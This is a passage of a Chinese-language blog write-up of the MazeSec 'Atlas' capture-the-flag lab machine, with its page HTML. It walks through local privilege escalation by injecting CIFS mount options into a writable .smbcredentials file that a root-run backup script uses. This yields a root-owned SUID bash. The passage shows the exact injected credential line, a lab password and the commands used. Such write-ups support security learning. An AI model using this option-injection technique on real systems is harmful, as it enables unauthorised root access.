+	srcset="/p/mazesec-atlas/assets/image-20261129213226392_hu11886019499031933771.png 480w, /p/mazesec-atlas/assets/image-20261129213226392_hu11177809509393078894.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261129213226392"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="185"
+		data-flex-basis="446px"
+	
+></p>
+<p>使用泄露的凭证进行登录。</p>
+<p><img src="/p/mazesec-atlas/assets/image-20261129213506528.png"
+	width="1038"
+	height="640"
+	srcset="/p/mazesec-atlas/assets/image-20261129213506528_hu2606701218181524460.png 480w, /p/mazesec-atlas/assets/image-20261129213506528_hu3683268272932870124.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261129213506528"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="162"
+		data-flex-basis="389px"
+	
+></p>
+<h2 id="提权">提权
+</h2><p>查看剩下的两个文件：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">svc-ops@Atlas:~$ cat .smbcredentials 
+</span></span><span class="line"><span class="cl"><span class="nv">username</span><span class="o">=</span>svc-backup
+</span></span><span class="line"><span class="cl"><span class="nv">password</span><span class="o">=</span>SMB-Backup-2026!
+</span></span><span class="line"><span class="cl">svc-ops@Atlas:~$ cat README 
+</span></span><span class="line"><span class="cl">ATLAS nightly backup archive
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>一份是 SMB 凭证，另一个则是提示每晚会备份。</p>
+<p>而根据之前 <code>/admin</code> 泄露的信息可知 SMB 共享位于 <code>//127.0.0.1/atlas-backup</code>：</p>
+<p><img src="/p/mazesec-atlas/assets/image-20261129214122003.png"
+	width="755"
+	height="343"
+	srcset="/p/mazesec-atlas/assets/image-20261129214122003_hu16971924787089160780.png 480w, /p/mazesec-atlas/assets/image-20261129214122003_hu16145525159491741208.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261129214122003"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="220"
+		data-flex-basis="528px"
+	
+></p>
+<p>尝试访问，也是只有 <code>README</code>。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">svc-ops@Atlas:~$ smbclient //127.0.0.1/atlas-backup -U svc-backup
+</span></span><span class="line"><span class="cl">Password <span class="k">for</span> <span class="o">[</span>WORKGROUP<span class="se">\s</span>vc-backup<span class="o">]</span>:
+</span></span><span class="line"><span class="cl">Try <span class="s2">&#34;help&#34;</span> to get a list of possible commands.
+</span></span><span class="line"><span class="cl">smb: <span class="se">\&gt;</span> ls
+</span></span><span class="line"><span class="cl">  .                                   D        <span class="m">0</span>  Fri Nov <span class="m">27</span> 22:52:55 <span class="m">2026</span>
+</span></span><span class="line"><span class="cl">  ..                                  D        <span class="m">0</span>  Fri Nov <span class="m">27</span> 22:52:55 <span class="m">2026</span>
+</span></span><span class="line"><span class="cl">  README                              N       <span class="m">29</span>  Sun Oct <span class="m">18</span> 12:42:05 <span class="m">2026</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">                <span class="m">9468048</span> blocks of size 1024. <span class="m">8536120</span> blocks available
+</span></span><span class="line"><span class="cl">smb: <span class="se">\&gt;</span> get README
+</span></span><span class="line"><span class="cl">getting file <span class="se">\R</span>EADME of size <span class="m">29</span> as README <span class="o">(</span>3.5 KiloBytes/sec<span class="o">)</span> <span class="o">(</span>average 3.5 KiloBytes/sec<span class="o">)</span>
+</span></span><span class="line"><span class="cl">smb: <span class="se">\&gt;</span> <span class="nb">exit</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>查看进程：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ps aux
+</span></span></code></pre></td></tr></table>
+</div>
+</div><ul>
+<li><code>a</code>：<strong>all</strong>，显示所有用户的进程，不只是当前用户</li>
+<li><code>u</code>：<strong>user-oriented</strong>，以用户友好格式展示，带用户名、CPU、内存占用</li>
+<li><code>x</code>：<strong>x</strong>，显示没有关联终端（无 TTY）的后台进程、守护进程</li>
+</ul>
+<p><img src="/p/mazesec-atlas/assets/image-20261129214352294.png"
+	width="847"
+	height="63"
+	srcset="/p/mazesec-atlas/assets/image-20261129214352294_hu5526400679822107895.png 480w, /p/mazesec-atlas/assets/image-20261129214352294_hu12133388210829365099.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261129214352294"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="1344"
+		data-flex-basis="3226px"
+	
+></p>
+<p>找到了 <code>root</code> 运行的 <code>backup-agent.py</code> 文件。</p>
+<p>文件可读，读取：</p>
+<p><img src="/p/mazesec-atlas/assets/image-20261129214454083.png"
+	width="1357"
+	height="1127"
+	srcset="/p/mazesec-atlas/assets/image-20261129214454083_hu17070444470439947900.png 480w, /p/mazesec-atlas/assets/image-20261129214454083_hu17217733832814626714.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261129214454083"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="120"
+		data-flex-basis="288px"
+	
+></p>
+<p>脚本的作用是，先取消 <code>/mnt/atlas-backup</code> 的挂载，然后再通过 <code>mount.cifs</code> 重新挂载 SMB 共享到 <code>/mnt/atlas-backup</code>。</p>
+<p>核心代码是：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="n">pw</span> <span class="o">=</span> <span class="n">pwd</span><span class="o">.</span><span class="n">getpwnam</span><span class="p">(</span><span class="s2">&#34;svc-ops&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="n">opts</span> <span class="o">=</span> <span class="s2">&#34;credentials=</span><span class="si">%s</span><span class="s2">,uid=</span><span class="si">%d</span><span class="s2">,gid=</span><span class="si">%d</span><span class="s2">,vers=3.0&#34;</span> <span class="o">%</span> <span class="p">(</span><span class="n">CRED</span><span class="p">,</span> <span class="n">pw</span><span class="o">.</span><span class="n">pw_uid</span><span class="p">,</span> <span class="n">pw</span><span class="o">.</span><span class="n">pw_gid</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="n">res</span> <span class="o">=</span> <span class="n">run</span><span class="p">([</span><span class="s2">&#34;/usr/sbin/mount.cifs&#34;</span><span class="p">,</span> <span class="n">SHARE</span><span class="p">,</span> <span class="n">MOUNT</span><span class="p">,</span> <span class="s2">&#34;-o&#34;</span><span class="p">,</span> <span class="n">opts</span><span class="p">])</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><code>pwd.getpwnam(&quot;svc-ops&quot;)</code> 从 <code>/etc/passwd</code> 中读取 <code>svc-ops</code> 用户的信息。</p>
+<p><code>-o</code> 为挂载配置参数，这里的参数是 <code>credentials=/home/svc-ops/.smbcredentials,uid=1001,gid=1001,vers=3.0</code>。</p>
+<p>这个脚本中，我们唯一能控制得就是 <code>.smbcredentials</code>，因为我们对其拥有写权限。</p>
+<p>这里需要利用 <code>CVE-2026-104715</code>，</p>
+<blockquote>
+<p><a class="link" href="https://nvd.nist.gov/vuln/detail/cve-2026-104715"  target="_blank" rel="noopener"
+    >https://nvd.nist.gov/vuln/detail/cve-2026-104715</a></p>
+<p>cifs-utils 中发现了一个漏洞。该漏洞允许非特权本地用户提升权限。当特权服务使用用户控制的凭据文件挂载通用 Internet 文件系统 (CIFS) 共享时，输入值在组装成挂载选项之前没有经过适当的清理。本地攻击者可以利用此漏洞注入未经授权的挂载选项，从而绕过权限检查并以管理员（root）权限执行文件。</p>
+</blockquote>
+<blockquote>
+<p><a class="link" href="https://bugzilla.redhat.com/show_bug.cgi?id=2545023"  target="_blank" rel="noopener"
+    >https://bugzilla.redhat.com/show_bug.cgi?id=2545023</a></p>
+<p>PoC：</p>
+<p>​	由于凭证里的值<strong>没有对逗号、等号这类分隔符做过滤</strong>，类似下面这种恶意内容：</p>
+<p>​	username=smbuser,uid=0,forceuid,file_mode=04755</p>
+<p>​	不会被当成字面用户名，而是被解析成额外的 CIFS 挂载选项。</p>
+</blockquote>
+<p>也就是说我们可以通过 <code>.smbcredentials</code> 中的 <code>username</code> 参数实现注入。</p>
+<p>先将 <code>bash</code> 复制一份到共享中。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">cp /bin/bash /mnt/atlas-backup/bash
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>然后注入参数：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nb">printf</span> <span class="s1">&#39;username=svc-backup,uid=0,gid=0,forceuid,forcegid,file_mode=04755,dir_mode=0777\npassword=SM
+</span></span></span><span class="line"><span class="cl"><span class="s1">B-Backup-2026!\n&#39;</span> &gt; .smbcredentials 
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>重新挂载之后，共享中所有文件属主都变为 <code>root</code>，且拥有 SUID 。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">svc-ops@Atlas:~$ sleep 10<span class="p">;</span>ls -l /mnt/atlas-backup/bash
+</span></span><span class="line"><span class="cl">-rwsr-xr-x    <span class="m">1</span> root     root        <span class="m">789472</span> Nov <span class="m">29</span> 21:53 /mnt/atlas-backup/bash
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>运行其中的 <code>bash</code>，加  <code>-p</code> 防止 <code>bash</code> 自动将 euid 降级为 ruid。</p>
+<p>使用 <code>setpriv</code> 将真实 <code>uid/gid</code> 切到 <code>0</code>。</p>
+<p><img src="/p/mazesec-atlas/assets/image-20261129220015686.png"
+	width="952"
+	height="383"
+	srcset="/p/mazesec-atlas/assets/image-20261129220015686_hu10608601869040125209.png 480w, /p/mazesec-atlas/assets/image-20261129220015686_hu16758494009255043096.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261129220015686"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="248"
+		data-flex-basis="596px"
+	
+></p>
+
+</section>
+
+
+    <footer class="article-footer">
+    
+
+    
+    <section class="article-copyright">
+        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-copyright" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="12" r="9" />
+  <path d="M14.5 9a3.5 4 0 1 0 0 6" />
+</svg>
+
+
+
+        <span>Licensed under CC BY-NC-SA 4.0</span>
+    </section>
+    </footer>
+
+
+    
+</article>
+
+    
+
+    
+
+<aside class="related-content--wrapper">
+    <h2 class="section-title">相关文章</h2>
+    <div class="related-content">
+        <div class="flex article-list--tile">
+            
+                
+<article class="">
+    <a href="/p/mazesec-boson/">
+        
+        
+
+        <div class="article-details">
+            <h2 class="article-title">MazeSec Boson</h2>
+        </div>
+    </a>
+</article>
+
+            
+                
+<article class="">
+    <a href="/p/mazesec-devot/">
+        
+        
+
+        <div class="article-details">
+            <h2 class="article-title">MazeSec Devot</h2>
+        </div>
+    </a>
+</article>
+
+            
+                
+<article class="">
+    <a href="/p/mazesec-sshhole/">
+        
+        
+
+        <div class="article-details">
+            <h2 class="article-title">Mazesec sshhole</h2>
+        </div>
+    </a>
+</article>
+
+            
+        </div>
+    </div>
+</aside>
+
+     
+    
+        
+    
+
+    <footer class="site-footer">
+    <section class="copyright">
+        &copy; 
+        
+        2026 Sp1ke
+    </section>
+    
+    <section class="powerby">
+        
+            记录安全学习 <br/>
+        使用 <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> 构建 <br />
+        主题 <b><a href="https://github.com/CaiJimmy/hugo-theme-stack" target="_blank" rel="noopener" data-version="3.26.0">Stack</a></b> 由 <a href="https://jimmycai.com" target="_blank" rel="noopener">Jimmy</a> 设计
+    </section>
+</footer>
+
+
+    
+<div class="pswp" tabindex="-1" role="dialog" aria-hidden="true">
+
+    
+    <div class="pswp__bg"></div>
+
+    
+    <div class="pswp__scroll-wrap">
+
+        
+        <div class="pswp__container">
+            <div class="pswp__item"></div>
+            <div class="pswp__item"></div>
+            <div class="pswp__item"></div>
+        </div>
+
+        
+        <div class="pswp__ui pswp__ui--hidden">
+
+            <div class="pswp__top-bar">
+
+                
+
+                <div class="pswp__counter"></div>
+
+                <button class="pswp__button pswp__button--close" title="Close (Esc)"></button>
+
+                <button class="pswp__button pswp__button--share" title="Share"></button>
+
+                <button class="pswp__button pswp__button--fs" title="Toggle fullscreen"></button>
+
+                <button class="pswp__button pswp__button--zoom" title="Zoom in/out"></button>
+
+                
+                
+                <div class="pswp__preloader">
+                    <div class="pswp__preloader__icn">
+                        <div class="pswp__preloader__cut">
+                            <div class="pswp__preloader__donut"></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="pswp__share-modal pswp__share-modal--hidden pswp__single-tap">
+                <div class="pswp__share-tooltip"></div>
+            </div>
+
+            <button class="pswp__button pswp__button--arrow--left" title="Previous (arrow left)">
+            </button>
+
+            <button class="pswp__button pswp__button--arrow--right" title="Next (arrow right)">
+            </button>
+
+            <div class="pswp__caption">
+                <div class="pswp__caption__center"></div>
+            </div>
+
+        </div>
+
+    </div>
+
+</div><script 
+                src="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/photoswipe.min.js"integrity="sha256-ePwmChbbvXbsO02lbM3HoHbSHTHFAeChekF1xKJdleo="crossorigin="anonymous"
+                defer
+                >
+            </script><script 
+                src="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/photoswipe-ui-default.min.js"integrity="sha256-UKkzOn/w1mBxRmLLGrSeyB4e1xbrp4xylgAWb3M42pU="crossorigin="anonymous"
+                defer
+                >
+            </script><link 
+                rel="stylesheet" 
+                href="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/default-skin/default-skin.min.css"crossorigin="anonymous"
+            ><link 
+                rel="stylesheet" 
+                href="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/photoswipe.min.css"crossorigin="anonymous"
+            >
+
+            </main>
+        </div>
+        <script 
+                src="https://cdn.jsdelivr.net/npm/node-vibrant@3.1.6/dist/vibrant.min.js"integrity="sha256-awcR2jno4kI5X0zL8ex0vi2z&#43;KMkF24hUW8WePSA9HM="crossorigin="anonymous"
+                
+                >
+            </script><script type="text/javascript" src="/ts/main.js" defer></script>
+<script>
+    (function () {
+        const customFont = document.createElement('link');
+        customFont.href = "https://fonts.googleapis.com/css2?family=Lato:wght@300;400;700&display=swap";
+
+        customFont.type = "text/css";
+        customFont.rel = "stylesheet";
+
+        document.head.appendChild(customFont);
+    }());
+</script>
+<style>
+.article-content .highlight-wrap {
+  position: relative;
+  overflow: hidden;
+  border-radius: var(--card-border-radius);
+}
+.article-content .highlight-wrap .highlight {
+  margin:0;
+}
+ 
+.article-content .highlight-wrap.collapse {
+  max-height: 380px;
+}
+ 
+.article-content .highlight-wrap.collapse::after {
+  content: "";
+  position: absolute;
+  left:0;
+  bottom:0;
+  width:100%;
+  height: 80px;
+  background: linear-gradient(transparent, var(--pre-background-color));
+  pointer-events: none;
+}
+ 
+.article-content .code-expand-btn {
+  position:absolute;
+  bottom:8px;
+  right:12px;
+  z-index:2;
+  border: none;
+  padding: 4px 8px;
+  border-radius: 6px;
+  background: var(--card-background);
+  color: var(--text-color);
+  cursor: pointer;
+}
+</style>
+<script>
+document.addEventListener('DOMContentLoaded', ()=>{
+  document.querySelectorAll('.highlight-wrap').forEach(wrap=>{
+    const btn = wrap.querySelector('.code-expand-btn');
+    btn.addEventListener('click', ()=>{
+      wrap.classList.toggle('collapse');
+      btn.innerText = wrap.classList.contains('collapse') ? "▼ 展开" : "▲ 收起";
+    })
+  })
+})
+</script>
+
+    </body>
+</html>
